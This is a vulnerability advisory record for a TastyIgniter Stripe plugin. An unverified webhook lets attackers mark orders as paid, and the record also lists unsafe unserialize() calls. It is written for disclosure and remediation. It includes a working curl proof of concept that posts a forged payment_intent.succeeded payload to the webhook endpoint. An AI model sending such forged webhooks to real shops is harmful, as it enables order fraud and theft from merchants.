@@ -1,0 +1,237 @@
+advisory_id: GHSA-v7c9-gjc9-fv7g
+datasource_id: github_osv/GHSA-v7c9-gjc9-fv7g
+datasource_url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/12/GHSA-v7c9-gjc9-fv7g/GHSA-v7c9-gjc9-fv7g.json
+aliases:
+  - CVE-2026-69180
+summary: |
+  TastyIgniter: Forged Webhook Payload Leads to Order Fraud Without Payment
+  # Security Advisory: Forged Webhook Payload Leads to Order Fraud Without Payment
+
+  ## Summary
+
+  | Field | Details |
+  |---|---|
+  | **Package** | `tastyigniter/ti-ext-payregister` |
+  | **Affected File** | `src/Payments/Stripe.php` — `getWebhookPayload()` (lines 741–754) |
+  | **Affected Versions** | All current versions (tested on v4.2.1) |
+  | **CWE** | [CWE-345 — Insufficient Verification of Data Authenticity](https://cwe.mitre.org/data/definitions/345.html) |
+  | **Reported** | 2026-04-20 |
+
+  ---
+
+  ## Description
+
+  The Stripe payment gateway webhook handler accepts forged webhook payloads **without signature verification** when the webhook secret is not configured. Because the webhook secret is an optional field (not enforced by validation), an unauthenticated attacker can send a crafted `payment_intent.succeeded` webhook to mark any order as paid without making an actual payment.
+
+  ---
+
+  ## Root Cause
+
+  In `src/Payments/Stripe.php`:
+
+  ```php
+  protected function getWebhookPayload(): array
+  {
+      if (!$webhookSecret = $this->getWebhookSecret()) {
+          // No webhook secret configured → payload accepted WITHOUT any verification
+          return json_decode(request()->getContent(), true);
+      }
+
+      // Signature is only verified when the webhook secret IS configured
+      $event = Webhook::constructEvent(
+          request()->getContent(),
+          request()->header('stripe-signature'),
+          $webhookSecret,
+      );
+
+      return $event->toArray();
+  }
+  ```
+
+  When no webhook secret is set, the handler returns the raw, unverified request body directly. The webhook secret fields (`test_webhook_secret` / `live_webhook_secret`) are **optional** in the admin payment settings form — only the Publishable Key and Secret Key are enforced by validation.
+
+  Additionally, the webhook endpoint is explicitly excluded from CSRF protection in `Extension.php` (line 161):
+
+  ```php
+  VerifyCsrfToken::except(['ti_payregister/*']);
+  ```
+
+  This means the endpoint is both **unauthenticated** and **CSRF-exempt**, making it trivially exploitable from any external origin.
+
+  ---
+
+  ## Proof of Concept
+
+  ### Step 1 — Confirm the webhook secret is not configured
+
+  Navigate to `/admin/payments/edit/stripe`. The **Test Webhook Secret** and **Live Webhook Secret** fields are empty by default and not required.
+
+  ### Step 2 — Send a forged webhook
+
+  ```bash
+  curl -X POST https://[target]/ti_payregister/stripe_webhook/handle \
+    -H "Content-Type: application/json" \
+    -d '{
+      "type": "payment_intent.succeeded",
+      "data": {
+        "object": {
+          "id": "pi_forged_intent",
+          "status": "succeeded",
+          "metadata": {
+            "order_id": 1
+          }
+        }
+      }
+    }'
+  ```
+
+  **Response:** `HTTP 200 — "Webhook Handled"`
+
+  ### Step 3 — Verify order status
+
+  After `ProcessStripeWebhookJob` executes (dispatched with a 1-minute delay), the order's **Payment Attempts** tab shows:
+
+  > *"Payment successful via webhook"*
+
+  The order is marked as paid and a **Refund** action button appears, confirming the forged webhook was fully processed.
+
+  ### Validated On
+
+  | Environment | Details | Result |
+  |---|---|---|
+  | Local instance | TastyIgniter v4.2.1, PHP 8.3.30, MySQL 8.0 | ✅ Order marked `processed = true` |
+  | Official demo | Created via tastyigniter.com demo feature | ✅ HTTP 200, payment log entry created |
+
+  ---
+
+  ## Impact
+
+  - **Financial theft** — Attackers place orders and receive goods or services without making any payment.
+  - **No authentication required** — The webhook endpoint is fully public and CSRF-exempt.
+  - **Scalable** — Any `order_id` can be targeted; an attacker only needs to know or enumerate order IDs.
+  - **Vulnerable by default** — Webhook secrets are empty on fresh installations, making all new deployments immediately exploitable.
+
+  ---
+
+  ## Recommended Fixes
+
+  ### Option A — Reject webhooks when no secret is configured *(recommended)*
+
+  ```php
+  protected function getWebhookPayload(): array
+  {
+      if (!$webhookSecret = $this->getWebhookSecret()) {
+          throw new \Exception('Webhook secret is not configured. Webhooks cannot be processed securely.');
+      }
+
+      $event = Webhook::constructEvent(
+          request()->getContent(),
+          request()->header('stripe-signature'),
+          $webhookSecret,
+      );
+
+      return $event->toArray();
+  }
+  ```
+
+  ### Option B — Make the webhook secret a required field
+
+  Enforce `test_webhook_secret` / `live_webhook_secret` as required in the payment settings validation rules when Stripe is enabled.
+
+  ### Option C — Verify via the Stripe API directly
+
+  Before marking any order as paid, verify the payment intent directly against the Stripe API regardless of webhook signature status.
+
+  ---
+
+  ## Additional Finding: Insecure Deserialization (CWE-502)
+
+  Five instances of `unserialize()` were identified **without** the `allowed_classes` restriction across `tastyigniter/core` and `tastyigniter/ti-ext-cart`:
+
+  | # | File | Location |
+  |---|---|---|
+  | 1 | `src/System/Models/Settings.php` | `getValueAttribute()` |
+  | 2 | `src/System/Traits/CombinesAssets.php` | `getCache()` |
+  | 3 | `src/Main/Classes/MediaLibrary.php` | Cache handling |
+  | 4 | `src/Flame/Database/Concerns/HasAttributes.php` | `fromSerialized()` |
+  | 5 | `ti-ext-cart/src/Cart.php` | `restore()` |
+
+  **Fix:** Add `['allowed_classes' => false]` to all `unserialize()` calls, or migrate to `json_decode()` where the data format permits.
+
+  ---
+
+  ## Disclosure Timeline
+
+  | Date | Event |
+  |---|---|
+  | 2026-04-20 | Vulnerability discovered and validated |
+  | 2026-04-20 | Report sent to support@tastyigniter.com |
+
+  ---
+
+  > This report was submitted following responsible disclosure practices and was not publicly disclosed prior to vendor notification.
+impacted_packages:
+  - purl: pkg:composer/tastyigniter/ti-ext-payregister
+    affected_versions: vers:composer/>=4.0.0
+    fixed_versions:
+    affected_packages:
+      - pkg:composer/tastyigniter/ti-ext-payregister@4.0.0
+      - pkg:composer/tastyigniter/ti-ext-payregister@4.0.1
+      - pkg:composer/tastyigniter/ti-ext-payregister@4.0.2
+      - pkg:composer/tastyigniter/ti-ext-payregister@4.0.3
+      - pkg:composer/tastyigniter/ti-ext-payregister@4.0.4
+      - pkg:composer/tastyigniter/ti-ext-payregister@4.0.5
+      - pkg:composer/tastyigniter/ti-ext-payregister@4.0.6
+      - pkg:composer/tastyigniter/ti-ext-payregister@4.0.7
+      - pkg:composer/tastyigniter/ti-ext-payregister@4.0.8
+      - pkg:composer/tastyigniter/ti-ext-payregister@4.1.0
+      - pkg:composer/tastyigniter/ti-ext-payregister@4.1.1
+      - pkg:composer/tastyigniter/ti-ext-payregister@4.1.2
+      - pkg:composer/tastyigniter/ti-ext-payregister@4.2.0
+      - pkg:composer/tastyigniter/ti-ext-payregister@4.3.0
+      - pkg:composer/tastyigniter/ti-ext-payregister@4.3.1
+      - pkg:composer/tastyigniter/ti-ext-payregister@4.4.0
+      - pkg:composer/tastyigniter/ti-ext-payregister@4.4.1
+      - pkg:composer/tastyigniter/ti-ext-payregister@4.4.2
+      - pkg:composer/tastyigniter/ti-ext-payregister@4.4.3
+      - pkg:composer/tastyigniter/ti-ext-payregister@4.4.4
+      - pkg:composer/tastyigniter/ti-ext-payregister@4.4.5
+    fixed_packages: []
+    fixed_in_commits: []
+    introduced_in_commits: []
+severities:
+  - score: '8.6'
+    scoring_system: cvssv3.1
+    scoring_elements: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:C/C:N/I:H/A:N
+    published_at:
+    url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/12/GHSA-v7c9-gjc9-fv7g/GHSA-v7c9-gjc9-fv7g.json
+  - score: HIGH
+    scoring_system: generic_textual
+    scoring_elements:
+    published_at:
+    url:
+weaknesses:
+  - CWE-502
+  - CWE-345
+references:
+  - url: https://github.com/tastyigniter/TastyIgniter
+    reference_type:
+    reference_id:
+  - url: https://github.com/tastyigniter/TastyIgniter/releases/tag/v4.3.1
+    reference_type:
+    reference_id:
+  - url: https://github.com/tastyigniter/TastyIgniter/security/advisories/GHSA-v7c9-gjc9-fv7g
+    reference_type:
+    reference_id:
+  - url: https://nvd.nist.gov/vuln/detail/CVE-2026-69180
+    reference_type:
+    reference_id:
+exploits: []
+status: Published
+date_published: '2026-12-03 00:38:15+00:00'
+computed_metrics:
+  precedence: 200
+  is_curation: no
+  exploitability: '0.5'
+  weighted_severity: '7.7'
+  risk_score: '3.9'
